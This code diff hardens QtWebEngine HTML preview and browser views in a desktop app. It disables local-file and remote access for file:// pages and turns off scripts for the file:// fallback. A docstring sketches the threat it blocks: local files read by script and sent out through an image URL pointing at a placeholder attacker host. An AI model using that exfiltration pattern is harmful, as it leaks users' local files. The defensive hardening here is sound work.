@@ -20,6 +20,58 @@ from codepulse.desktop.theme.desktop_typography import set_ui_height
 _prewarmed = None
 
 
+def _web_attribute(settings_cls, name):
+    """取 WebAttribute 枚举成员；Qt6 换过命名空间（类上 / 内嵌 WebAttribute）。"""
+    enum = getattr(settings_cls, "WebAttribute", settings_cls)
+    return getattr(enum, name, None)
+
+
+def javascript_allowed_for(url) -> bool:
+    """`file://` 页面不给脚本执行权；http 预览照常。
+
+    抽成独立函数是为了让"哪类页面禁脚本"这件事能被直接断言，而不是埋在
+    `load()` 的分支里。
+    """
+    try:
+        return not url.isLocalFile()
+    except AttributeError:
+        return True
+
+
+def apply_page_security(page, *, javascript=True):
+    """收紧内嵌页面的本地内容权限。
+
+    QtWebEngine 的默认值是 `LocalContentCanAccessFileUrls=true`，也就是
+    `file://` 页面可以用 XHR/fetch 读同一台机器上的其它本地文件；而
+    `<img src="https://attacker/?d=…">` 这类子资源请求不受该开关限制，于是
+    "读本地文件 → 拼进图片 URL"就是一条完整的外发路径。预览的 HTML 可能来自
+    模型生成、也可能来自项目里下载的不可信文件，因此这三项一律关掉：
+
+    * `LocalContentCanAccessFileUrls=False` —— 本地页面不得再读其它本地文件
+    * `LocalContentCanAccessRemoteUrls=False` —— 本地页面不得跨到远程源
+    * `JavascriptCanOpenWindows=False` —— 页面不能自开新窗口（`newWindowRequested`
+      另有处理，这里是第二道）
+
+    `javascript=False` 只用在 `file://` 回退上：静态服务起不来时，纯 HTML/CSS
+    仍然可看，但脚本连"读文件"的入口都没有。模块脚本在 `file://` 下本来就被
+    Chromium 丢弃，禁掉不损失可用性。
+    """
+    try:
+        from PySide6.QtWebEngineCore import QWebEngineSettings
+    except ImportError:
+        return
+    settings = page.settings()
+    for name, enabled in (
+        ("LocalContentCanAccessFileUrls", False),
+        ("LocalContentCanAccessRemoteUrls", False),
+        ("JavascriptCanOpenWindows", False),
+        ("JavascriptEnabled", bool(javascript)),
+    ):
+        attribute = _web_attribute(QWebEngineSettings, name)
+        if attribute is not None:
+            settings.setAttribute(attribute, enabled)
+
+
 def prewarm_web_engine():
     """预建 Chromium 视图；动画启动在交棒后调用，极简启动卡期间同步调用。
 
@@ -37,7 +89,9 @@ def prewarm_web_engine():
         return
     view = QWebEngineView()
     profile = QWebEngineProfile(view)
-    view.setPage(QWebEnginePage(profile, view))
+    page = QWebEnginePage(profile, view)
+    apply_page_security(page)
+    view.setPage(page)
     view.page().setBackgroundColor(theme.token_color('canvas'))
     view.load(QUrl('about:blank'))
     _prewarmed = view
@@ -120,7 +174,9 @@ class HtmlPreview(QWidget):
             return None
         view = QWebEngineView(self)
         self.profile = QWebEngineProfile(view)
-        view.setPage(QWebEnginePage(self.profile, view))
+        page = QWebEnginePage(self.profile, view)
+        apply_page_security(page)
+        view.setPage(page)
         view.loadFinished.connect(self._load_finished)
         self.view = view
         self.layout().addWidget(view, 1)
@@ -134,6 +190,9 @@ class HtmlPreview(QWidget):
         if view is None:
             return False
         self._requested = self.page_url(self.path)
+        # 静态服务起不来时才走 file://：这类页面不给脚本执行权，避免它读本机
+        # 其它文件再拼进 `<img src=https://…>` 外发。纯 HTML/CSS 照旧可见。
+        apply_page_security(view.page(), javascript=javascript_allowed_for(self._requested))
         self.hint.hide()
         view.show()
         view.setUrl(self._requested)
@@ -309,9 +368,13 @@ class WorkspaceBrowser(QWidget):
             self.view = QWebEngineView(self)
             # A private profile isolates conversation browsing from system cookies.
             self.profile = QWebEngineProfile(self)
-            self.view.setPage(QWebEnginePage(self.profile, self.view))
+            page = QWebEnginePage(self.profile, self.view)
+            apply_page_security(page)
+            self.view.setPage(page)
             view = self.view
         self.view = view
+        # 预热视图可能是在收紧设置之前建的；收养后统一再应用一次。
+        apply_page_security(self.view.page())
         self.view.page().newWindowRequested.connect(lambda request: request.openIn(self.view.page()))
         self.profile.downloadRequested.connect(self._download)
         self.view.urlChanged.connect(self._url_changed)
